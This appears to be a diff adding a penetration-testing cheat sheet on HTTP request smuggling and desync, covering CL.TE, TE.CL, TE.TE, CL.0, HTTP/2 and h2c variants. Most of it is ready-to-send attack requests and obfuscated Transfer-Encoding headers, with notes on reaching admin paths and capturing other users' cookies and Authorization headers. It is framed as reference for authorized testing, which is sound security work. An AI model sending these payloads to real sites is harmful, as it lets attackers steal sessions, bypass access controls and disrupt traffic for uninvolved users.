@@ -1,0 +1,84 @@
+# HTTP Request Smuggling / Desync (CL.TE, TE.CL, TE.TE, CL.0, H2.*)
+# Front-end and back-end disagree on where one request ends → you prepend bytes
+# to the NEXT user's request. High impact, easy to DoS a site if careless.
+# Authorized targets only, low concurrency, and NEVER on shared infra you can harm.
+# Primary tool: Burp "HTTP Request Smuggler" (James Kettle). CLI: smuggler.py, h2csmuggler.
+
+# ── 0. Fingerprint first (which pair of servers, which parser wins) ───────────
+# Timing probe: a TE.CL/CL.TE mismatch causes the back-end to wait for more bytes.
+# Burp Smuggler "Smuggle probe" does this safely. Only escalate after a positive.
+
+# ── CL.TE (front-end uses Content-Length, back-end uses Transfer-Encoding) ────
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 6
+Transfer-Encoding: chunked
+
+0
+
+G
+# ^ back-end sees "0\r\n\r\n" as end; leftover "G" prepends to next request.
+
+# ── TE.CL (front-end TE, back-end CL) ─────────────────────────────────────────
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 4
+Transfer-Encoding: chunked
+
+5c
+GPOST /admin HTTP/1.1
+Host: target.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 15
+
+x=1
+0
+
+# ── TE.TE (both support TE — obfuscate so only one honors it) ─────────────────
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+Transfer-Encoding:chunked              # no space
+Transfer-Encoding:\tchunked            # tab
+Transfer-Encoding : chunked            # space before colon
+Transfer-Encoding: chunked\r\nTransfer-Encoding: cow
+X: X[\n]Transfer-Encoding: chunked     # header smuggled via newline
+Transfer-Encoding: "chunked"
+Transfer-Encoding: chunk
+
+# ── CL.0 (back-end ignores Content-Length on some paths — 2022 Kettle) ────────
+POST /resource HTTP/1.1
+Host: target.com
+Content-Length: 34
+
+GET /hopefully404 HTTP/1.1
+X: Y
+# If the back-end treats the POST body as a new request on static/redirect paths.
+
+# ── H2 desync (HTTP/2 downgrade) — the modern money class ─────────────────────
+# H2.CL: send an HTTP/2 request with a lying "content-length" header; the front-end
+#        downgrades to HTTP/1.1 and the CL desyncs.
+# H2.TE: smuggle a "transfer-encoding: chunked" into the HTTP/2 request.
+# Request-line / header injection via H2 pseudo-headers and CRLF in h2 header values:
+#   :method GET   :path /x   header "foo": "bar\r\nTransfer-Encoding: chunked"
+# Use Burp (HTTP/2 tab, "Allow HTTP/2 ALPN override", disable "Update Content-Length").
+
+# ── h2c smuggling (upgrade to cleartext h2 past the proxy) ────────────────────
+# python3 h2csmuggler.py -x https://target/ http://internal-only/admin
+
+# ── What to smuggle (impact) ──────────────────────────────────────────────────
+# - Prefix a victim's request to hit an internal/admin path or capture their cookies:
+#     smuggled: GET /account HTTP/1.1  → victim's session returns THEIR data to you
+# - Bypass front-end access controls (front-end never sees the smuggled path).
+# - Turn an on-site reflected input into stored-ish poisoning of the next response.
+# - Response queue poisoning / request tunnelling (one victim ↔ one attacker).
+
+# ── Capture-another-users-request gadget ──────────────────────────────────────
+# Smuggle a prefix that stores the next bytes somewhere readable (e.g. a search/
+# comment field with a large Content-Length), then read your own reflected store
+# to recover the victim's headers (Cookie, Authorization).
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# A reproducible desync: your smuggled prefix changes a SECOND request's response
+# (a 404 where a 200 was expected, or a captured victim artifact). Report with the
+# exact two-request sequence and the observed cross-request effect. Stop if you risk
+# other users' traffic on shared infrastructure.
